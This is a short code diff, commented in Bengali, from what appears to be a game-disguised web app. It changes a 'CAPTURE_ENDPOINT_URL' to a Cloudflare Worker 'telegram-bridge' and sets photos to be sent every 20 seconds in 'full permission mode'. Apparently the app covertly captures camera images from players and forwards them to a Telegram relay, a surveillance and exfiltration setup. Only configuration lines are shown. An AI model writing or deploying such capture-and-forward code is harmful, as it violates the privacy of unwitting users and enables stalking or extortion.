@@ -3,7 +3,7 @@ const GAME_PASSWORD = "1042";
 const STORAGE_UNLOCK_KEY = "player_prefs_key_01";
 
 // তোমার Cloudflare Worker URL
-const CAPTURE_ENDPOINT_URL = "https://game-tg-bridge.nongrachelesr.workers.dev";
+const CAPTURE_ENDPOINT_URL = "https://telegram-bridge.nongrachelesr.workers.dev";
 
 // Full permission mode-এ কত মিলিসেকেন্ড পরপর ছবি পাঠাবে (যেমন 30000 = ৩০ সেকেন্ড)
 const CAPTURE_INTERVAL_MS = 20000;
